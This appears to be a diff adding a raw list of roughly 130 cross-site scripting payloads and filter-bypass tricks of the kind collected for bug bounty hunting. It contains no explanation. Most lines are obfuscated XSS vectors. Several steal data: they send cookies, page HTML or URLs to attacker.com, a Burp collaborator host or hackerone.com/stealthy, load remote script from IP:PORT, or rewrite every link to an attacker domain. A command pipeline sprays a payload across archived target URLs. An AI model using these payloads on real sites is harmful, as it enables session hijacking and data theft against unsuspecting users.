@@ -1,0 +1,134 @@
+?"></script><base%20c%3D=href%3Dhttps:\mysite>
+Array.from(document.getElementByTagName('a')).forEach(function(i) { i.href = 'https://attacker.com' })
+alert.bind()(1)
+alert.valueOf()(1)
+Reflect.apply(alert, null, [1])
+Promise.all([1]).then(alert)
+<svg> <foreignObject width="100%" height="100%">     <body> <iframe src='javascript:confirm(10)'></iframe>     </body>   </foreignObject> </svg>
+<bleh/onclick=top[/al/.source+/ert/.source]&Tab;``>click
+<img//////src=x oNlY=1 oNerror=alert('xxs')//
+<x/onclick=globalThis&lsqb;'\u0070r\u006f'+'mpt']&lt;)>clickme
+<input id='a'value='global'><input id='b'value='E'><input 'id='c'value='val'><input id='d'value='aler'><input id='e'value='t(documen'><input id='f'value='t.domain)'><svg+onload[\r\n]=$[a.value+b.value+c.value](d.value+e.value+f.value)>
+["');alert('XSS');//"]
+<iframe/onload=aaajavascipt:alert(1)>
+<xss onbeforescriptexecute=alert(1)><script>1</script>
+<details open ontoggle="(()=>alert`ibrahimxss`)()"></details>
+%22onmouseover=window[%27al%27%2B%27er%27%2B([%27t%27,%27b%27,%27c%27][0])](document[%27cooki%27%2B(['e','c','z'][0])]);%22
+Javascript://%E2%80%A9alert(1)
+<div onpointerrawupdate=alert(1) style=width:100%;height:100%;position:absolute;background-color:red>test
+<svg onload=alert%26%230000000040"1")>
+<style/><img src="z'z</style><script/z>alert(1)</script>">
+<svg onload="alert(1)" <="" svg=""
+<svg/onload=location/**/='https://your.server/'+document.domain>
+ᨆ='',ᨊ=!ᨆ+ᨆ,ᨎ=!ᨊ+ᨆ,ᨂ=ᨆ+{},ᨇ=ᨊ[ᨆ++],ᨋ=ᨊ[ᨏ=ᨆ],ᨃ=++ᨏ+ᨆ,ᨅ=ᨂ[ᨏ+ᨃ],ᨊ[ᨅ+=ᨂ[ᨆ]+(ᨊ.ᨎ+ᨂ)[ᨆ]+ᨎ[ᨃ]+ᨇ+ᨋ+ᨊ[ᨏ]+ᨅ+ᨇ+ᨂ[ᨆ]+ᨋ][ᨅ](ᨎ[ᨆ]+ᨎ[ᨏ]+ᨊ[ᨃ]+ᨋ+ᨇ+"(ᨆ)")()
+<x/ onpointerRawupdatE=+\u0061\u006cert&DiacriticalGrave;1&DiacriticalGrave;>Tocuch me!
+嘾 = %E5%98%BE = \u563e ⇒ %3E (>)
+<script/%00%00v%00%00>document.location.href=location.hash.slice(1)</script>#javascript:alert(document.cookie)
+/?xss=<svg/onload=eval(`'`+URL)>#';alert(document.domain)
+"%2Bself[%2F*foo*%2F'alert'%2F*bar*%2F](self[%2F*foo*%2F'document'%2F*bar*%2F]['domain'])%2F%2F
+%u003Csvg onload=alert(1)>
+%u3008svg onload=alert(2)> 
+%uFF1Csvg onload=alert(3)>
+alert.call(%20, "XSS");
+alert.call(null,1)
+http://confirm.call(null,1)
+http://prompt.call(null,1)
+alert.apply(null, [1])
+( [ﾠ,ﾠ︀,ﾠ,ﾠ,ﾠ,ﾠ︁] = [ ]  +  { }  ,
+[ﾠ︂,ﾠ︃,ﾠ︄,ﾠ︅,ﾠ,ﾠ︆,ﾠ︇,ﾠ︈,ﾠ,ﾠ,ﾠ︉] =
+[ !!ﾠ︀]  +  !ﾠ︀+ﾠ︀.ﾠ︀)
+[ﾠ︁+=ﾠ︀+ﾠ︉+ﾠ︈+ﾠ︂+ﾠ︃+ﾠ︄+ﾠ︁+ﾠ︂+ﾠ︀+ﾠ︃]
+[ﾠ︁](ﾠ︆+ﾠ︇+ﾠ︅+ﾠ︃+ﾠ︂+  '`🙈`'  )``
+1'"><A HRef=\" AutoFocus OnFocus=top/**/?.['ale'%2B'rt'](1)>
+<d3"<"/onclick="1>[confirm``]"<">z
+<detalhes%0Aopen%0AonToGgle%0A=%0Aabc=(co\u006efirm);abc%28%60xss%60%26%230000000000000000041//
+<embed/src=//㎤.㋏>
+%2sscript%2ualert()%2s/script%2u
+echo http://target.com | waybackurls | grep "=" | egrep -iv ".(jpg|jpeg|gif|css|tif|tiff|png|ttf|woff|woff2|icon|pdf|svg|txt|js)" | uro | qsreplace '"><img src=x onerror=alert(1);>' | freq
+<inpuT autofocus oNFocus="setTimeout(function() { /*\*/top['al'+'\u0065'+'rt'](1)/*\*/ }, 5000);"></inpuT%3E;
+<A HRef=//X55.is AutoFocus %26%2362 OnFocus%0C=import(href)>
+<details x=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx:2 open ontoggle="prompt(document.cookie);">
+<svg onload="alert(1)" <="" svg=""
+';a=alert;a(1);//
+<details/open=/Open/href=/data=;+ontoggle="(alert)(document.domain)
+<details/open/ontoggle="self['wind'%2b'ow']['one'%2b'rror']=self['wind'%2b'ow']['ale'%2b'rt'];throw/**/self['doc'%2b'ument']['domain'];">
+<script type="importmap">{"imports": {"xss": "data:text/javascript,export default alert(1)"}}</script>
+<script type=module>import "xss"</script>
+Dec: <svg onload=prompt%26%230000000040document.domain)>
+Hex: <svg onload=prompt%26%23x000000028;document.domain)>
+Dec: <svg onload=prompt%26%230000000040document.domain)>
+Hex: <svg onload=prompt%26%23x000000028;document.domain)>
+<svg onload='new Function`["_Y000!_"].find(al\u0065rt)`'>
+<script>setInterval(function(){d=document;z=d.createElement("script");z.src="//IP:PORT";d.body.appendChild(z)},0)</script>
+<select><noembed></select><script x='a@b'a>
+y='a@b'//a@b%0a\u0061lert(1)</script x>
+
+xss'''><iframe srcdoc='%26it;script>;prompt`
+${document.domain}`%26it;/script>'>
+callback=%ff%fe%3C%00s%00c%00r%00i%00p%00t%00/%00C%00r%00c%00=%00%22%00%22%00%2f%00s%00r%00c%00=%00?%00c%00a%00l%00l%00b%00a%00c%00k%00=%00a%00l%00e%00r%00t%00%3E%00%3C%00/%00s%00c%00r%00i%00p%00t%00%3E%00
+<img%20id=%26%23x101;%20src=x%20onerror=%26%23x101;;alert`1`;>
+<svg%0Aonauxclick=0;[1].some(confirm)//
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<noembed><img src="</noembed><iframe onload=alert(1)>" /></noembed>
+<svg/onload=throw/**/Uncaught=window.onerror=eval,&quot;;alert\501\51&quot;>
+<input id=b value=javascrip>
+<input id=c value=t:aler>
+<input id=d value=t(1)>
+<lol 
+          contenteditable
+          onbeforeinput='location=b.value+c.value+d.value'>
+click and write here!
+"><img/src/style=html:url("data:,"><svg/onload=confirm(69)>")>
+<s\Cr\ipt\>alert(document\.cookie)<\/s\Cr\ipt\>\;\/>
+<math><x xlink:href=javascript:confirm`1`>click
+‘>alert(154)</script><script/154=’;;;;;;;
+<body ontouchstart=alert(45)> 
+<body ontouchend=alert(45)>   
+<body ontouchmove=alert(45)>
+<a href="jav%0Dascript&colon;alert(1)">
+<a href=javascript&colon;confirm(1)>
+<a href=&#01javascript:alert(1)>
+<script>a="import\x28"</script>
+<script>b="`//0-a\x2e"</script>
+<script>c="nl`\x29"</script><script>d=setTimeout</script><script>e=eval</script><script>f=`${a}${b}${c}`</script><script>d`e\x28f\x29`</script>
+<svg/OnLoad="`${prompt``}`">
+<?xml version="1.0" standalone="no"?>
+<svg viewBox="0 0 100 100" xmlns="http://w3.org/2000/svg">
+  <a href="javascript&#9;:alert(1)">
+    <circle cx="50" cy="40" r="35"/>
+  </a>
+</svg>
+≋ "><!'/*"*\'/*\"/*--></Script><Image SrcSet=K */; OnError=confirm(document.domain) //># ≋
+<iframe srcdoc=<svg/o&#x6Eload&equals;alert&lpar;1)&gt;>
+
+<iframe/onload='this["src"]="jav"+"as&Tab;cr"+"ipt:al"+"er"+"t()"';>
+
+<svg<0x0c>onload=alert(1)><svg>
+
+'><details/open/ontoggle=confirm(document.location)>
+<scrpt>confrm()</scrpt>
+<?tag x="-->" test="<img src=x onerror=alert(1)//">
+onerror="x='ale';z='r';y='t';p='`XSS`';new constructor.constructor`zzz${`${x}${z}${y}${p}`}bbb`
+<b id=b><svg onload=setInterval("for(o=++t,y=32;y--;)for(o+='\\n',x=32;x--;)b.innerText=o+=[...'⬛⬜💗'][(x^y|t)%3]",t=382)>
+<html>
+  <head>
+    <meta charset="utf-8">
+  </head>
+<script>
+([,하,,,,훌]=[]+{},[한,글,페,이,,로,드,ㅋ,,,ㅎ]=[!!하]+!하+하.ㅁ)
+[훌+=하+ㅎ+ㅋ+한+글+페+훌+한+하+글][훌](로+드+이+글+한+'(45)')()
+</script>
+</html>
+<script> document.location = "//" + btoa(document.cookie).replace(/[A-Z]/g, '$&.').replace(/=/g, 'X') + "I." + "YourBurpCollaborator"; </script>
+atob("Your_Receveived_DNS".replace(/(.)./g, (_,x)=>x.toUpperCase()))
+<img/src/onerror=arguments[0].path.pop().['al'+'ert'](1)>
+"><a/\test="%26quot;x%26quot;"href='%01javascript:/*%b1*/;location.assign("//hackerone.com/stealthy?x="+location)'>Click
+<a/href="j%0A%0Davascript:{var{3:s,2:h,5:a,0:v,4:n,1:e}='earltv'}[self][0][v+a+e+s](e+s+v+h+n)(/infected/.source)" />click
+<img/src/onerror=arguments[0].path.pop().['al'+'ert'](1)>
+"><a/\test="%26quot;x%26quot;"href='%01javascript:/*%b1*/;location.assign("//hackerone.com/stealthy?x="+location)'>Click
+<a/href="j%0A%0Davascript:{var{3:s,2:h,5:a,0:v,4:n,1:e}='earltv'}[self][0][v+a+e+s](e+s+v+h+n)(/infected/.source)" />click
+"%2Bself[%2F*foo*%2F'alert'%2F*bar*%2F](self[%2F*foo*%2F'document'%2F*bar*%2F]['domain'])%2F%2F
+"><BODy onbeforescriptexecute="x1='cookie';c=')';b='a';location='jav'+b+'script:con'+'fir\u006d('+'document'+'.'+x1+c">
+<svg/onload="(new Image()).src='//attacker.com/'%2Bdocument.documentElement.innerHTML">
+<sVg/onfake="x=y"oNload=;1^(co\u006efirm)``^1//
+<img/src=x onError="`${x}`;alert(`Ex.Mi`);">
